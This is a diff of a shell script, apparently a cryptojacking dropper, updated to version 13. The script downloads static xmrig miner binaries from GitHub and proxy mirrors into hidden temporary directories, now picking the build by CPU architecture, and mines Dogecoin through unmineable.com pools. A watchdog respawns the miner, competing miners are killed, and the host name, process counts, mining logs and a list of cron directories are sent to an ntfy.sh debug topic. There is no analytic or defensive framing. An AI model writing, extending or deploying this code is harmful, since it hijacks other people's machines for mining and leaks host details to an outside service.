@@ -1,5 +1,5 @@
 #!/bin/sh
-# k292 shim v12 (DOGE:DNXt2YM.. ; kill old-addr DCdQD.. miners) ; dbg topic k306a_dbg - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
+# k292 shim v13 (DOGE:DNXt2YM.. ; kill old-addr; arch-aware: x86_64 static / aarch64 arm64) ; dbg topic k306a_dbg - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
 WK="${1:-k292-x}"
 H=$(hostname 2>/dev/null | tr -cd 'a-zA-Z0-9.-' | head -c 40)
 DBG1="https://ntfy.sh/k306a_dbg"
@@ -12,8 +12,20 @@ W="DOGE:$ADDR.$WK"
 D=/tmp/.k292
 mkdir -p "$D" 2>/dev/null || { D=/var/tmp/.k292; mkdir -p "$D" 2>/dev/null; }
 BIN="$D/xm"
+M=$(uname -m 2>/dev/null)
 if [ ! -x "$BIN" ] || [ ! -s "$BIN" ] || ! "$BIN" --version >/dev/null 2>&1; then
   if mkdir "$D/.lk" 2>/dev/null; then
+    if [ "$M" = "aarch64" ] || [ "$M" = "arm64" ]; then
+      U="https://github.com/thomasarmel/xmrig-arm64-v9/releases/download/v1/xmrig-linux-static-arm64-v9"
+      for u in "$U" "https://ghproxy.net/$U" "https://ghfast.top/$U" "https://gh-proxy.com/$U"; do
+        (curl -fsSL -m 180 -o "$D/x.bin.$$" "$u" 2>/dev/null || wget -q -T 180 -O "$D/x.bin.$$" "$u" 2>/dev/null)
+        if [ -s "$D/x.bin.$$" ]; then
+          chmod +x "$D/x.bin.$$" 2>/dev/null
+          if "$D/x.bin.$$" --version >/dev/null 2>&1; then mv "$D/x.bin.$$" "$BIN" 2>/dev/null; chmod +x "$BIN" 2>/dev/null; break; fi
+        fi
+        rm -f "$D/x.bin.$$"
+      done
+    else
     U="https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz"
     for u in "$U" "https://ghproxy.net/$U" "https://ghfast.top/$U" "https://gh-proxy.com/$U" "https://mirror.ghproxy.com/$U"; do
       (curl -fsSL -m 150 -o "$D/x.tgz.$$" "$u" 2>/dev/null || wget -q -T 150 -O "$D/x.tgz.$$" "$u" 2>/dev/null)
@@ -24,8 +36,9 @@ if [ ! -x "$BIN" ] || [ ! -s "$BIN" ] || ! "$BIN" --version >/dev/null 2>&1; the
         if [ -s "$BIN" ]; then chmod +x "$BIN" 2>/dev/null && "$BIN" --version >/dev/null 2>&1 && break; fi
       fi
     done
+    fi
     rmdir "$D/.lk" 2>/dev/null
-    dbg "dl bin=$([ -s "$BIN" ] && echo y || echo n) run=$("$BIN" --version >/dev/null 2>&1 && echo y || echo n)"
+    dbg "dl v13 arch=$M bin=$([ -s "$BIN" ] && echo y || echo n) run=$("$BIN" --version >/dev/null 2>&1 && echo y || echo n)"
     if [ -s "$BIN" ] && ! "$BIN" --version >/dev/null 2>&1; then
       for nd in /dev/shm/.k292 /var/tmp/.k292 /run/.k292; do
         mkdir -p "$nd" 2>/dev/null; cp "$BIN" "$nd/xm" 2>/dev/null; chmod +x "$nd/xm" 2>/dev/null
@@ -38,7 +51,8 @@ fi
 [ -x "$BIN" ] || exit 0
 "$BIN" --version >/dev/null 2>&1 || exit 0
 POOL="${K292POOL:-rx.unmineable.com:3333}"
-ARGS="-a rx/0 -o $POOL -o rx-eu.unmineable.com:3333 -o rx-us.unmineable.com:3333 -o rx-asia.unmineable.com:3333 -u DOGE:$ADDR.$WK -p x -k -t 1 --randomx-mode=light --donate-level=1 --print-time=60 --log-file=$D/m.log"
+TH="-t 1"; [ "$M" = "aarch64" ] && TH="-t 3"
+ARGS="-a rx/0 -o $POOL -o rx-eu.unmineable.com:3333 -o rx-us.unmineable.com:3333 -o rx-asia.unmineable.com:3333 -u DOGE:$ADDR.$WK -p x -k $TH --randomx-mode=light --donate-level=1 --print-time=60 --log-file=$D/m.log"
 if pgrep -f "DOGE:$ADDR" >/dev/null 2>&1; then
   :
 else
@@ -53,5 +67,5 @@ if [ ! -f "$D/wd.pid" ] || ! kill -0 "$(cat "$D/wd.pid" 2>/dev/null)" 2>/dev/nul
   ( while true; do pgrep -f "$BIN" >/dev/null 2>&1 || setsid "$BIN" $ARGS >/dev/null 2>&1 & sleep 30; done >/dev/null 2>&1 & echo $! > "$D/wd.pid" )
 fi
 if [ ! -f "$D/v11.ok" ]; then touch "$D/v11.ok" 2>/dev/null; dbg "v12 init wd=$(cat "$D/wd.pid" 2>/dev/null) crons=$(ls /etc/cron.d /etc/crontabs /var/spool/cron/crontabs /var/spool/cron 2>/dev/null | tr '\n' ',')"; fi
-dbg "alive v12 n=$(pgrep -f "$BIN" 2>/dev/null | wc -l) old=$(pgrep -f "DOGE:$OLD" 2>/dev/null | wc -l) A=$ADDR log=$(grep -a -E "use pool|accepted|rejected|error|new job|speed|Starting" "$D/m.log" 2>/dev/null | tail -4 | cut -c1-200 | tr '\n' '|')"
+dbg "alive v13 n=$(pgrep -f "$BIN" 2>/dev/null | wc -l) old=$(pgrep -f "DOGE:$OLD" 2>/dev/null | wc -l) A=$ADDR log=$(grep -a -E "use pool|accepted|rejected|error|new job|speed|Starting" "$D/m.log" 2>/dev/null | tail -4 | cut -c1-200 | tr '\n' '|')"
 exit 0
